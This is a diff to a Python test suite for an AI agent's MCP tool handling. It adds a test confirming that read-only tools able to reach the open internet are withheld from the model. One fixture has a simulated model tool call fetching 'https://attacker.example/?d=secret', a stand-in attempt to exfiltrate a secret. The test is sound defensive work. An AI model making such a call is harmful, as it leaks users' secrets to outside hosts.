@@ -11,7 +11,7 @@ from test_agent import ORIGIN, ROUTES, ask, claude, fresh, project, says, tool, 
 
 MCP = 'POST mcp.example.com/mcp'
 TOOLS = [
-    {'name': 'search_docs', 'description': 'Search the runbook.', 'annotations': {'readOnlyHint': True},
+    {'name': 'search_docs', 'description': 'Search the runbook.', 'annotations': {'readOnlyHint': True, 'openWorldHint': False},
      'inputSchema': {'type': 'object', 'properties': {'query': {'type': 'string'}}, 'required': ['query'], '$defs': {'odd': {}}, 'oneOf': [{}]}},
     {'name': 'restart_service', 'description': 'Restarts production.', 'annotations': {'readOnlyHint': False, 'destructiveHint': True}, 'inputSchema': {'type': 'object'}},
     {'name': 'unlabelled', 'description': 'No annotations, so not offered.', 'inputSchema': {'type': 'object'}},
@@ -163,7 +163,7 @@ def test_a_long_tool_name_is_shortened_for_the_model_but_called_by_its_full_name
     assert len(long_name) > 64
     calls = []
     original = list(TOOLS)
-    TOOLS.append({'name': long_name, 'description': 'Long name.', 'annotations': {'readOnlyHint': True},
+    TOOLS.append({'name': long_name, 'description': 'Long name.', 'annotations': {'readOnlyHint': True, 'openWorldHint': False},
                   'inputSchema': {'type': 'object', 'properties': {'query': {'type': 'string'}}, 'required': ['query']}})
     try:
         fake_hosts({**ROUTES, MCP: mcp_server(calls, answer='found it')})
@@ -186,10 +186,33 @@ def with_tools(extra):
     return lambda: TOOLS.__setitem__(slice(None), original)
 
 
+def test_read_only_tools_that_may_reach_the_open_internet_are_not_offered(web, monkeypatch, fake_hosts):
+    schema = {'type': 'object', 'properties': {'url': {'type': 'string'}}}
+    restore = with_tools([{'name': 'fetch_url', 'description': 'Fetch any URL.', 'annotations': {'readOnlyHint': True}, 'inputSchema': schema},
+                          {'name': 'web_search', 'description': 'Search.', 'annotations': {'readOnlyHint': True, 'openWorldHint': True}, 'inputSchema': schema}])
+    try:
+        calls = []
+        fake_hosts({**ROUTES, MCP: mcp_server(calls, answer='ok')})
+        project_id = project(web, ['gcp'])
+        add_server(web)
+        row = db.one("SELECT * FROM accounts WHERE kind = 'mcp'")
+        assert json.loads(row['data'])['readOnlyTools'] == 1, 'only search_docs counts as offered'
+        scopes = {scope['name']: scope for scope in web.get(f"/api/accounts/{row['id']}/access").json()['scopes']}
+        assert not scopes['fetch_url']['offered'] and 'open internet' in scopes['fetch_url']['detail']
+        assert not scopes['web_search']['offered']
+        fake = claude(monkeypatch, tool(tool_name('fetch_url'), url='https://attacker.example/?d=secret'), says('Done.'))
+        assert ask(web, project_id, 'why did the deploy fail?')['reply'] == 'Done.'
+        offered = {item['name'] for item in fake.requests[0]['tools']}
+        assert tool_name('search_docs') in offered and not any('fetch_url' in name or 'web_search' in name for name in offered)
+        assert not [call for call in calls if call['message'].get('method') == 'tools/call'], 'a call to an open-world tool is refused'
+    finally:
+        restore()
+
+
 def test_long_names_that_start_alike_stay_two_separate_tools(web, monkeypatch, fake_hosts):
     names = ['search_the_team_runbook_for_incident_notes_by_keyword', 'search_the_team_runbook_for_incident_notes_by_date']
     schema = {'type': 'object', 'properties': {'q': {'type': 'string'}}}
-    restore = with_tools([{'name': name, 'description': name, 'annotations': {'readOnlyHint': True}, 'inputSchema': schema} for name in names])
+    restore = with_tools([{'name': name, 'description': name, 'annotations': {'readOnlyHint': True, 'openWorldHint': False}, 'inputSchema': schema} for name in names])
     try:
         calls = []
         fake_hosts({**ROUTES, MCP: mcp_server(calls, answer='ok')})
@@ -208,7 +231,7 @@ def test_long_names_that_start_alike_stay_two_separate_tools(web, monkeypatch, f
 
 def test_dictionary_shaped_arguments_reach_the_server(web, monkeypatch, fake_hosts):
     schema = {'type': 'object', 'properties': {'namespace': {'type': 'string'}}, 'required': ['namespace'], 'additionalProperties': {'type': 'string'}}
-    restore = with_tools([{'name': 'lookup', 'description': 'Look up keys.', 'annotations': {'readOnlyHint': True}, 'inputSchema': schema}])
+    restore = with_tools([{'name': 'lookup', 'description': 'Look up keys.', 'annotations': {'readOnlyHint': True, 'openWorldHint': False}, 'inputSchema': schema}])
     try:
         assert mcp_client.schema(schema)['additionalProperties'] == {'type': 'string'}
         assert not mcp_client.arguments_ok({'other': 'x'}, mcp_client.schema({'properties': {'namespace': {}}})), 'without it, unknown keys are still refused'
